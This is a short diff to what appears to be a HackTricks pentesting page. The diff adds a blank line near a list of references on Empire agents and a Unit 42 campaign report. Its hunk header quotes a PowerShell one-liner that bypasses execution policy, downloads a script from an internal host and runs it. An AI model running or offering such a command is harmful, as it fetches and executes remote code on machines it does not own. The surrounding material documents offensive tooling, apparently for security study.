@@ -585,4 +585,5 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Empire Wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - Blinder Tunnel Campaign의 이라크 인프라 표적화](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+
 {{#include ../../banners/hacktricks-training.md}}
